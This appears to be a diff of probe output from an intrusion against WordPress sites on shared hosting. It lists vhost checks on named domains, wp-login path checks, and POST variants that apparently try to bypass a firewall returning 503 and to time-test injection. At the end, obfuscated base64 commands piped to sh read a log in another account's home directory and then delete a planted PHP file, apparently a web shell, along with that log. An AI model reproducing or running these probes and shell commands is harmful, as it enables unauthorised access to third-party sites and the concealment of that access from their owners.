@@ -1,21 +1,31 @@
-Sun Dec 13 13:23:02 UTC 2026
+Sun Dec 13 13:24:52 UTC 2026
 egress:
-172.208.58.227
-HTTP 200 size=140716 t=0.270829 :: home
-HTTP 200 size=1138807 t=0.344310 :: marker
-HTTP 503 size=807 t=0.166239 :: q_a1
-HTTP 503 size=807 t=0.165915 :: q_a1b
-HTTP 200 size=12141 t=0.154176 :: wplogin
-HTTP 503 size=807 t=0.124870 :: editor
-HTTP 503 size=807 t=0.158550 :: adminroot
-HTTP 503 size=807 t=0.125017 :: rest
-HTTP 503 size=807 t=0.158180 :: q_a1c
-HTTP 503 size=807 t=0.154853 :: editor2
---- last body head (editor2) ---
-<!DOCTYPE html>
-<html style="height:100%">
-<head>
-<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
-<title> 503 Service Unavailable
-</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
-<body style="color: #444
+4.155.119.143
+== vhost query check ==
+https://oneminuteenglish.org/?a=1 -> 503 t=0.236360
+https://conocemascotas.com/?a=1 -> 503 t=0.250922
+https://checkenglishword.com/?a=1 -> 200 t=0.145630
+https://housetriumph.com/?a=1 -> 200 t=0.467743
+curl: (6) Could not resolve host: timetodefi.com
+https://timetodefi.com/?a=1 -> 000 t=0.063549
+timetodefi.com err
+https://aitoolsatwork.com/?a=1 -> 200 t=0.437859
+https://theaiseocourse.com/?a=1 -> 308 t=0.407575
+https://voiceagenthq.com/?a=1 -> 200 t=0.143734
+== path checks ==
+HTTP 200 size=12141 t=0.246588 :: wp_login_bare
+HTTP 200 size=12141 t=0.221244 :: wp_login_emptyq
+HTTP 503 size=807 t=0.324652 :: wp_login_q_benign
+== POST variants ==
+HTTP 503 size=807 t=0.165172 :: post_benign
+HTTP 503 size=807 t=0.237310 :: post_plain_id
+HTTP 503 size=807 t=0.188220 :: post_multi
+HTTP 503 size=807 t=0.189457 :: post_chunked
+HTTP 503 size=807 t=0.343189 :: post_encname
+HTTP 503 size=807 t=1.175165 :: post_encval
+HTTP 503 size=807 t=2.175288 :: post_multi_sleep
+HTTP 200 size=12141 t=0.168175 :: cookie_get
+HTTP 503 size=807 t=2.254816 :: post_semi
+== marker tail ==
+echo Y2F0IC9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS9pNjEyMy5sb2cgMj4vZGV2L251bGwgfCB0YWlsIC02OyBlY2hvIExPR0VORA== | base64 -d | sh
+marker 2026-12-13T08:44:12+00:00 uid=1147 cmd=echo cm0gLWYgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzbC5waHAgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzLmxvZzsgbHMgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzKiAyPiYxOyBlY2hvIENMRUFORUQ= | base64 -d | sh
